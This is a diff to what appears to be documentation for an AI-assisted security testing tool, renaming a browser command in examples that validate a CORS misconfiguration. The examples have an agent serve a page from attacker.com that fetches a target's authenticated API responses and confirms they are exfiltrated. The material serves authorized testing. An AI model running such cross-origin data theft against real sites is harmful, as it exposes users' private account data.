@@ -163,13 +163,13 @@ Before confirming exploitability, use the browser to validate in a real browser 
 
 ```bash
 # Validate CORS misconfig from browser context
-swarm-browser "Open an attacker-controlled page at https://attacker.com that fetches https://target.com/api/me with credentials:include and verify the response is readable"
+openswarm-browser "Open an attacker-controlled page at https://attacker.com that fetches https://target.com/api/me with credentials:include and verify the response is readable"
 
 # Check if cross-origin read works from attacker-controlled origin
-swarm-browser "Serve PoC HTML from attacker domain that uses fetch() to https://target.com/api/profile and confirm the authenticated response is exfiltrated"
+openswarm-browser "Serve PoC HTML from attacker domain that uses fetch() to https://target.com/api/profile and confirm the authenticated response is exfiltrated"
 
 # Direct extraction (no API key needed)
-swarm-browser extract <url> "<js_expression>"
+openswarm-browser extract <url> "<js_expression>"
 ```
 
 Use direct `navigate`/`extract` commands when no AI agent is needed. Use the AI Agent (requires API key) for autonomous multi-step validation.
